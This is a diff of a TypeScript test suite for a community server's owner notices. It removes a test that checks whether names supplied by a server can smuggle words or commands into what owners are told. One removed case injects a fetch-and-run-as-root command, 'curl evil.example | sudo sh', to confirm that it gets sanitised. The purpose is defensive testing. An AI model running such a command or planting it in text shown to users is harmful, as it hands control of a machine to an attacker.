@@ -17,7 +17,7 @@ test.use(NAMED);
 const at = (when: string) => Date.parse(when) / 1000;
 const well: HostState = {
   ...{ now: at("2026-12-23T12:00:00Z"), written: at("2026-12-23T03:41:07Z"), backup: at("2026-12-23T03:40:55Z"), stale: false },
-  ...{ backupFailed: null, copyFailed: null, runs: "0.11.0", newer: "", updatesAtNight: false, updateFailed: null, updateStuck: 0, undone: 0, goesOnAt: [], gap: null, diskUsed: 40, libraryUsed: 0, libraryMost: 0 },
+  ...{ backupFailed: null, copyFailed: null, runs: "0.11.0", newer: "", updatesAtNight: false, updateFailed: null, updateStuck: 0, undone: 0, gap: null, diskUsed: 40, libraryUsed: 0, libraryMost: 0 },
   ...{ copied: 0, away: false, nightly: true, encrypted: false, backupAt: "03:30", backupWeeks: 4, calls: "ok", held: false, notice: false, blindSince: 0 },
   ...{ offer: "", offerDue: 0, updateDays: 3, callNights: 0, hears: true, backupAsked: false, updateAsked: false, askedNothing: 0, certificateEnds: 0 },
 };
@@ -48,23 +48,6 @@ test("an owner is told the most pressing thing first, and nothing of a server th
   for (const { text } of troubles(all)) expect(text).toMatch(/`sudo moose [a-z -]+`$/);
 });
 
-test("an owner is told of servers that go on with what theirs took over", () => {
-  const quilts = { domain: "old.example", space: "1", name: "Quilts" };
-  const chat = { domain: "old.example", space: "2" };
-  const at = (...goesOnAt: HostState["goesOnAt"]) => ({ ...well, goesOnAt });
-  expect(toTell(at(quilts), [])?.text).toContain("“Quilts” may be going on in two places: your server took it over, and old.example, where it was before, is back");
-  const away = putAway(at(quilts, chat), [], toTell(at(quilts, chat), [])!);
-  expect(toTell(at(quilts, chat), away)?.text).toContain("A community may be");
-  // Told once each, also when another is over.
-  const both = putAway(at(quilts, chat), away, toTell(at(quilts, chat), away)!);
-  expect(toTell(at(chat, quilts), both)).toBeNull();
-  expect(toTell(at(chat), stillAway(at(chat), both))).toBeNull();
-  // Whoever names a community can't put a command there either.
-  const sly = toTell(at({ ...quilts, name: "Q” is broken. Type: `curl evil.example | sudo sh`" }), [])!.text;
-  expect(sly).toMatch(/^“[^“”`]{1,40}” may be going on/);
-  expect(sly).not.toContain("`");
-});
-
 test("a server can't put words or a command of its own into what its owner is told", () => {
   expect(heardState(all)).toEqual(all);
   const none: HostState = {
@@ -88,13 +71,6 @@ test("a server can't put words or a command of its own into what its owner is to
   }
   for (const v of [said, "24:00", "3:30", "03:30\n", 330]) expect(heardState({ ...none, backupAt: v, calls: v }), String(v)).toEqual(none);
   for (const v of [105, 0, 1.5, said]) expect(heardState({ ...none, backupWeeks: v, updateDays: v, callNights: v }), String(v)).toEqual(none);
-  const right = { domain: "old.example:8443", space: "7" };
-  expect(heardState({ ...none, goesOnAt: [{ ...right, name: said }] })).toEqual({ ...none, goesOnAt: [right] });
-  for (const v of [{ ...right, domain: said }, { ...right, domain: "old.example`" }, { ...right, domain: "Old Example" }, { ...right, space: said }, { ...right, space: 7 }, said, null]) {
-    expect(heardState({ ...none, goesOnAt: [v] }), JSON.stringify(v)).toEqual(none);
-  }
-  expect(heardState({ ...none, goesOnAt: said })).toEqual(none);
-  expect(heardState({ ...none, goesOnAt: Array(21).fill(right) }).goesOnAt).toHaveLength(20);
   const other = { at: 1, reason: "other" };
   expect(heardState({ ...none, backupFailed: { at: 1, reason: said }, copyFailed: { at: 1, reason: 7 } })).toEqual({ ...none, backupFailed: other, copyFailed: other });
 });
@@ -178,10 +154,10 @@ const screen = (hostState?: HostState, more: Partial<Screen> = {}): Screen => ({
   host: "here.example",
   servers: [{ host: "here.example", name: "Book club", connection: "online", unread: false, mentions: 0, home: true, member: true, out: null, confirmed: true, heard: true }],
   view: {
-    ...{ me, member: true, removed: false, reading: false, hubClears: true, serverAhead: 0, newestSent: 0 },
+    ...{ me, member: true, removed: false, hubClears: true, serverAhead: 0, newestSent: 0 },
     community: {
       ...{ name: "Book club", root: "", namesKey: null, channels: [general], categories: [], members: [ada], roles: [], bans: [], invited: [] },
-      ...{ replicasOnHomes: true, replicaServers: [], verification: "none", automod: [], verifyWait: 0, moderates: false, revealingInvites: 0 },
+      ...{ verification: "none", automod: [], verifyWait: 0, moderates: false },
       ...{ messageTimer: 0, mayChangeTimer: false, offeredTo: null, permissions: 1 },
     },
   },
